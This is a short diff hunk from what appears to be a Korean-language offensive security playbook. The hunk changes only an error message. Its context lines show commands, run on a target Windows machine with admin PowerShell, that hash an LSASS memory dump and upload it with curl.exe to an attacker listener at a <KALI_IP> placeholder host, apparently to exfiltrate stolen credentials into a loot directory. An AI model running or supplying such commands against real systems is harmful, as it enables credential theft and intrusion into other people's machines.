@@ -241,7 +241,7 @@ cd /tmp/loot-http
 # 방법 2 — 대상 Windows 관리자 PowerShell: Windows에 내장된 curl.exe로 업로드
 (Get-FileHash C:\Temp\lsass.dmp -Algorithm SHA256).Hash
 curl.exe -f -sS -F "files=@C:\Temp\lsass.dmp" http://<KALI_IP>:8000/upload
-if ($LASTEXITCODE -ne 0) { throw '업로드 실패' }
+if ($LASTEXITCODE -ne 0) { throw 'upload fail' }
 ```
 
 ```bash
